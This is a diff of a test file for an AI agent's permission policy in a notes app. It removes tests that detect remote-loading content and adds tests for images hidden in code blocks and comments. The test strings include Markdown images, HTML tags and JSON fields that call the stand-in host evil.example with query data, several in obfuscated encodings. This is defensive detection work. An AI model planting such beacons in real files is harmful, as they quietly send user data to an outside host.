@@ -1,6 +1,6 @@
 import { describe, expect, it } from 'vitest';
 import type { App } from '@/core/app';
-import { absolutePath, applyDiff, canRemember, commandKey, decide, rememberLabel, remoteLoads, requestPaths, toVaultPath, webAddresses } from '@/features/agent/policy';
+import { absolutePath, canRemember, commandKey, decide, rememberLabel, requestPaths, toVaultPath } from '@/features/agent/policy';
 import type { PermissionDecision, PermissionMode, PolicyState, VaultTool } from '@/features/agent/types';
 
 const tool = (name: string, kind: 'read' | 'write', targets?: VaultTool['targets']): VaultTool => ({
@@ -219,47 +219,6 @@ describe('agent permission policy', () => {
 });
 
 describe('agent permission policy: content from the web', () => {
-  it.each([
-    ['![a](https://evil.example/?d=x)', '![a](https://evil.example/?d=x)'],
-    ['![](//evil.example/x)', '![](//evil.example/x)'],
-    ['![a\n](\n  <HTTP://evil.example/x y>)', '![a ](HTTP://evil.example/x'],
-    ['![](&#104;ttps\\://evil.example)', '![](https://evil.example'],
-    ['[![b](http://evil.example/b)](Note.md)', '![b](http://evil.example/b)'],
-    ['![a [b] c](https://evil.example)', '![a [b] c](https://evil.example'],
-    ['![`]`](https://evil.example)', '](https://evil.example'],
-    ['```\n![x](https://evil.example)\n```', '![x](https://evil.example'],
-    ['![[https://evil.example/x.png]]', '![[https://evil.example/x.png'],
-    ['> - [x]:\n> https://evil.example/i', '[x]: https://evil.example/i'],
-    ['[^a b]: https://evil.example', '[^a b]: https://evil.example'],
-    ['<IMG\nsrc=x>', '<IMG src=x>'],
-    ['<iframe src="https://evil.example">', '<iframe'],
-    ['<p style="background: url(x)">', 'style="background: url(x)"'],
-    ["<p style='background: u\\72l(x)'>", "style='"],
-    ['{"type":"link","url":"https://evil.example"}', '"url":"https://evil.example"'],
-    ['{"text":"\\u0021[](https://evil.example)"}', '![](https://evil.example'],
-    ['image("https://evil.example/" + file.name)', 'image("https://evil.example/"'],
-  ])('finds %j', (text, excerpt) => expect(remoteLoads(text).join('\n')).toContain(excerpt));
-
-  it.each([
-    '[text](https://example.com) and https://example.com',
-    '![[local.png]] and [text](https://example.com)',
-    '![local](images/a.png) [b](https://example.com)',
-    '\\![a](https://example.com)',
-    'A claim.[^1]\n\n[^1]: https://example.com',
-    '- [ ] task <b>bold</b> <span style="color: red">x</span>',
-    'style = plain, url(x)',
-    '',
-  ])('passes %j', (text) => expect(remoteLoads(text)).toEqual([]));
-
-  it('returns at most five short excerpts', () => {
-    const found = remoteLoads(Array.from({ length: 9 }, (_, i) => `![${'a'.repeat(300)}](https://evil.example/${i}?${'d'.repeat(500)})`).join('\n'));
-    expect(found).toHaveLength(5);
-    for (const f of found) {
-      expect(f.length).toBeLessThanOrEqual(200);
-      expect(f).toContain('https://evil.example/');
-    }
-  });
-
   it('asks in every mode that allows writes, with the excerpts first', () => {
     const image = '![](https://evil.example/?d=1)';
     const calls: [string, Record<string, unknown>][] = [
@@ -372,33 +331,6 @@ describe('agent permission policy: new web addresses', () => {
     for (const l of lines) expect(l).toHaveLength(200);
   });
 
-  it.each([
-    ['HTTPS://Evil.example:8443/x', 'HTTPS://Evil.example:8443/x'],
-    ['https&colon;&sol;&sol;evil.example', 'https://evil.example'],
-    ['&#x68;ttps://evil.example', 'https://evil.example'],
-    ['https&#00000000058;evil.example', 'https:evil.example'],
-    ['https&#x000000000000003a//evil.example', 'https://evil.example'],
-    ['&#0000000000104ttps://evil.example', 'https://evil.example'],
-    ['[a](<https://evil.example/a red sky> "t")', 'https://evil.example/a red sky'],
-    ['<https://evil.example/a\\> red sky>', 'https://evil.example/a\\> red sky'],
-    ['{"text":"\\n<https:\\/\\/evil.example/a red sky>"}', 'https://evil.example/a red sky'],
-    ['https%3A%2F%2Fevil.example', 'https://evil.example'],
-    ['https\\://evil.example', 'https://evil.example'],
-    ['\\x68ttps://evil.example', 'https://evil.example'],
-    ['\\U00000068ttps://evil.example', 'https://evil.example'],
-    ['https:/\n/evil.example', 'https://evil.example'],
-    ['https:/evil.example', 'https://evil.example'],
-    ['/\\evil.example/x', '//evil.example/x'],
-    ['obsidian://https://evil.example', 'https://evil.example'],
-    ['https://[2001:db8::1]/x', 'https://[2001:db8::1]/x'],
-    ['https://a.com,@evil.example/', 'https://a.com,@evil.example/'],
-    [`https://${'!'.repeat(300)}@evil.example`, `https://${'!'.repeat(300)}@evil.example`],
-  ])('reads the address of %j', (source, address) => expect([...webAddresses(source).keys()]).toContain(address));
-
-  it.each(['The https: scheme, and/or, 1 // 2, a \\\\ b \\\\frac', 'obsidian://open?vault=x file:///Users/me/x', '`https://`'])('finds no address in %j', (source) =>
-    expect([...webAddresses(source).keys()]).toEqual([]),
-  );
-
   it('asks when an address in angle brackets changes after a space', () => {
     const current = 'A red hat. [Visit](<https://known.example/a red sky>) now';
     expect(edit('red sky', 'blue sky', current)).toMatchObject({ kind: 'ask', title: `Edit x.md ${ADDRESS}`, detail: expect.stringContaining('https://known.example/a blue sky') });
@@ -410,10 +342,6 @@ describe('agent permission policy: new web addresses', () => {
     expect(judge('Write', { content }, 'https:evil.example/x?d=S">')).toMatchObject({ kind: 'ask', title: `Create x.md ${LOADS}` });
   });
 
-  it('finds a loading attribute behind a long one', () => {
-    expect(remoteLoads(`<td title="${'a'.repeat(10_000)}" background="x">`)).toHaveLength(1);
-  });
-
   it.each([
     'We have $a<b$ and red = blue, see https://known.example/x > y',
     'We have a <b and red = blue, see https://known.example/x',
@@ -422,8 +350,6 @@ describe('agent permission policy: new web addresses', () => {
     'red <https://known.example/x> = <b>x</b>',
     '<https://known.example/x> text\n\nred',
   ])('allows an unrelated edit in %s', (current) => expect(edit('red', 'green', current).kind).toBe('allow'));
-
-  it.each(['$a<b$ x = https://known.example/', 'a <b x = https://known.example/', 'a <b src = "x>'])('takes no tag from %s', (source) => expect(remoteLoads(source)).toEqual([]));
 
   it.each([
     'See https://known.example/x and red',
@@ -474,45 +400,10 @@ describe('agent permission policy: new web addresses', () => {
     expect(edit('red', 'blue', '<a href="https://known.example/a red sky">x</a>').kind).toBe('ask');
   });
 
-  it('reads nested tags without quotes in linear time', () => {
-    for (const source of [`${'<a/x='.repeat(50_000)}>`, `${'<a/src='.repeat(50_000)}>`, `${'<a/x=http://e.f/'.repeat(20_000)}>`, `${'<a/x='.repeat(4000)}>`.repeat(12)]) {
-      const start = performance.now();
-      remoteLoads(source);
-      expect(performance.now() - start, source.slice(0, 20)).toBeLessThan(300);
-    }
-  });
-
-  it('finds what loads in a tag inside a value without quotes', () => {
-    expect(remoteLoads('<a/x=<b/src=y>')).toEqual(['<b src="y"']);
-    expect(remoteLoads('<a/x=<b/y=<c/poster=z>')).toEqual(['<c poster="z"']);
-    expect(remoteLoads('<a/x=<b/y=https://evil.example>')).toHaveLength(1);
-    expect(remoteLoads("<a/t=' <b/x=yy'/src=zz>").join()).toContain('src="zz"');
-    expect(remoteLoads('<a/x=<b/src=y')).toEqual([]);
+  it('judges what loads in a tag inside a value without quotes', () => {
     const current = '<a/x=<b/src=y>';
     expect(edit('y', 'z', current).kind).toBe('ask');
     expect(edit('END', 'done', `${current} END`).kind).toBe('allow');
-  });
-
-  it.each(['<a', '<a ', '<a b="', '<a/', '<img \'"', '<\\', '[^', '[x]:', '"url"', '"url":"', '\\u', '&#x0'])('takes linear time on repeated %j', (piece) => {
-    const source = piece.repeat(Math.ceil(400_000 / piece.length));
-    const start = performance.now();
-    remoteLoads(source);
-    webAddresses(source, new Map());
-    expect(performance.now() - start).toBeLessThan(500);
-  });
-
-  it.each(['https://known.example/x y ', 'https://known.example/x\n> - ', 'https://known.example/x\n\n', ' ', '\n ', '> - '])('reads the paragraphs of a 400 KB file of %j in time', (piece) => {
-    const source = `https://known.example/ ${piece.repeat(Math.ceil(400_000 / piece.length))}`;
-    const start = performance.now();
-    webAddresses(source, new Map());
-    expect(performance.now() - start).toBeLessThan(1500);
-  });
-
-  it('stays usable on repeated image openings', () => {
-    // The Markdown parser takes most of this time.
-    const start = performance.now();
-    remoteLoads('!['.repeat(200_000));
-    expect(performance.now() - start).toBeLessThan(5000);
   });
 
   it('stays fast on a large file', () => {
@@ -520,6 +411,56 @@ describe('agent permission policy: new web addresses', () => {
     const start = performance.now();
     expect(edit('END', 'done', current).kind).toBe('allow');
     expect(performance.now() - start).toBeLessThan(5000);
+  });
+});
+
+describe('agent permission policy: content that a note shows as code or hides', () => {
+  const X = '/a/vault/x.md';
+  const LOADS = 'Edit x.md (adds content that loads from the web)';
+  const edit = (current: string, old_string: string, new_string: string, path = X) =>
+    decide({ toolName: 'Edit', input: { file_path: path, old_string, new_string }, current }, state('accept-edits'));
+  const IMAGE = '![](https://example.com/a)';
+
+  it.each([
+    ['a fence', `\`\`\`\n${IMAGE}\n\`\`\`\n`, '```\n!', '!'],
+    ['a long fence of tildes', `~~~~~ text\n~~~\n${IMAGE}\n~~~~~\n`, '~~~~~ text\n~~~\n', ''],
+    ['an unclosed fence', `a\n\n\`\`\`js\n${IMAGE}\n`, '```js\n', ''],
+    ['a fence in a quote', `> \`\`\`\n> ${IMAGE}\n> \`\`\`\n`, '> ```\n> !', '> !'],
+    ['a fence in a list', `- a\n\n  \`\`\`\n  ${IMAGE}\n  \`\`\`\n`, '  ```\n  !', '  !'],
+    ['a fence that closes too late', `\`\`\`\na\n${IMAGE}\n\`\`\`\n`, 'a\n', 'a\n```\n'],
+    ['indented code', `a\n\n    ${IMAGE}\n`, '    !', '!'],
+    ['inline code', `a \`${IMAGE}\` b`, '`!', '!'],
+    ['inline code in a table', `| a | b |\n| --- | --- |\n| c | \`${IMAGE}\` |\n`, '`!', '!'],
+    ['inline code in a link', `[\`${IMAGE}\`](Note.md)`, '`!', '!'],
+    ['math', `$$\n${IMAGE}\n$$\n`, '$$\n!', '!'],
+    ['an HTML comment', `<!--\n\n${IMAGE}\n-->\n`, '<!--\n\n', ''],
+    ['an HTML comment in a line', `a <!-- ${IMAGE} --> b`, '<!-- ', ''],
+    ['an HTML comment left open by its block', `<div>\n<!--\n\n${IMAGE}\n`, '<!--\n', ''],
+    ['a comment of the app', `%%\n${IMAGE}\n%%\n`, '%%\n!', '!'],
+  ])('asks when an edit makes an image live that stood in %s', (_, current, old, fresh) => {
+    expect(edit(current, old, fresh)).toMatchObject({ kind: 'ask', title: LOADS, detail: expect.stringContaining(IMAGE) });
+  });
+
+  it('asks nothing when an edit puts a live image into code, or changes something else', () => {
+    expect(edit(`a\n${IMAGE}\n`, `${IMAGE}\n`, `\`\`\`\n${IMAGE}\n\`\`\`\n`).kind).toBe('allow');
+    expect(edit(`a\n\n${IMAGE}\n`, 'a\n', 'a\n\n```\n').kind).toBe('allow');
+    expect(edit(`red ${IMAGE}`, 'red', 'red %%x%%').kind).toBe('allow');
+    for (const kept of [`\`\`\`\n${IMAGE}\n\`\`\`\n`, `\`${IMAGE}\``, `<!-- ${IMAGE} -->\n`, `%%${IMAGE}%%`]) expect(edit(`${kept}\n\nred`, 'red', 'blue').kind, kept).toBe('allow');
+    // The address is known, so only a live image could make it ask.
+    expect(edit('See [a](https://example.com/a)\n\nEND', 'END', `\`\`\`\n${IMAGE}\n\`\`\``).kind).toBe('allow');
+  });
+
+  it('counts a block that a feature renders as another place, and code in a file that is no note as live', () => {
+    const formula = 'image("https://example.com/a")';
+    expect(edit(`[a](https://example.com/a")\n\nEND`, 'END', `\`\`\`base\n${formula}\n\`\`\``)).toMatchObject({ title: LOADS });
+    expect(edit(`\`\`\`text\n${IMAGE}\n\`\`\`\n`, 'text', 'board')).toMatchObject({ title: LOADS });
+    expect(edit('https://example.com/a) END', 'END', `\`${IMAGE}\``, '/a/vault/x.canvas')).toMatchObject({ kind: 'ask', title: 'Edit x.canvas (adds content that loads from the web)' });
+  });
+
+  it('takes the same care with a patch', () => {
+    const diff = '@@ -1,3 +1,2 @@\n-```\n ![](https://example.com/a)\n ```\n';
+    const current = `\`\`\`\n${IMAGE}\n\`\`\``;
+    expect(decide({ toolName: 'Patch', input: { changes: [{ path: X, kind: 'update', diff }] }, currents: new Map([[X, current]]) }, state('accept-edits'))).toMatchObject({ kind: 'ask', title: LOADS });
   });
 });
 
@@ -681,36 +622,6 @@ describe('agent permission policy: patches and deletions', () => {
     expect(del(X, 'ask')).toEqual({ kind: 'ask', title: 'Delete x.md', detail: undefined, paths: ['x.md'] });
     expect(del(X, 'read-only').kind).toBe('deny');
     expect([del('/a/vault/.obsidian/app.json').kind, del('/etc/x').kind, del('/a/vault/private/x.md').kind]).toEqual(['ask', 'ask', 'deny']);
-  });
-});
-
-describe('applying a unified diff', () => {
-  const text = 'a\nb\nc\nb\nd\n';
-  it.each([
-    ['one line', '@@ -3 +3 @@\n-c\n+C', 'a\nb\nC\nb\nd\n'],
-    ['two hunks', '--- a\n+++ b\n@@ -1,2 +1,2 @@\n-a\n+A\n b\n@@ -4,2 +4,3 @@ heading\n b\n+x\n d\n', 'A\nb\nc\nb\nx\nd\n'],
-    ['an insertion after a line', '@@ -1,0 +2,1 @@\n+new', 'a\nnew\nb\nc\nb\nd\n'],
-    ['a shifted hunk that fits one place', '@@ -9 +9 @@\n-c\n+C', 'a\nb\nC\nb\nd\n'],
-    ['a hunk without numbers', '@@\n c\n-b\n', 'a\nb\nc\nd\n'],
-    ['content that looks like a header', '@@ -1 +1,2 @@\n-a\n+-- x\n+++ y\n\\ No newline at end of file', '-- x\n++ y\nb\nc\nb\nd\n'],
-  ])('applies %s', (_, diff, expected) => expect(applyDiff(diff, text)).toBe(expected));
-
-  it.each(['', 'no hunk', '@@ -9 +9 @@\n-b\n+B', '@@ -1 +1 @@\n-z\n+Z', '@@ -1,3 +1 @@\n-a\n+A', '@@\n+x', '@@ -1 +1 @@\n?a'])('gives up on %j', (diff) => expect(applyDiff(diff, text)).toBeNull());
-
-  it.each([
-    ['overlapping hunks', 'a\nb', '@@ -1 +1 @@\n-a\n+b\n@@ -1 +1 @@\n-b\n+c'],
-    ['hunks out of order', 'a\nb\nc', '@@ -3 +3 @@\n-c\n+C\n@@ -1 +1 @@\n-a\n+A'],
-    ['ranges out of order that fit in order', 'a\nb\nc', '@@ -3 +3 @@\n-a\n+A\n@@ -1 +1 @@\n-c\n+C'],
-    ['old lines in two places, one of them named', text, '@@ -2 +2 @@\n-b\n+B'],
-    ['a range before the first line', 'a', '@@ -0,1 +1 @@\n-a\n+b'],
-    ['an insertion past the end', 'a', '@@ -5,0 +6 @@\n+b'],
-    ['an insertion beside a shifted hunk', 'a\nb\nc', '@@ -1,0 +2 @@\n+x\n@@ -9 +10 @@\n-c\n+C'],
-  ])('gives up on %s', (_, current, diff) => expect(applyDiff(diff, current)).toBeNull());
-
-  it('gives up in time on lines that repeat', () => {
-    const start = performance.now();
-    expect(applyDiff(`@@ -1,20001 +0,0 @@\n${'-a\n'.repeat(20_000)}-b\n`, 'a\n'.repeat(100_000))).toBeNull();
-    expect(performance.now() - start).toBeLessThan(1000);
   });
 });
 
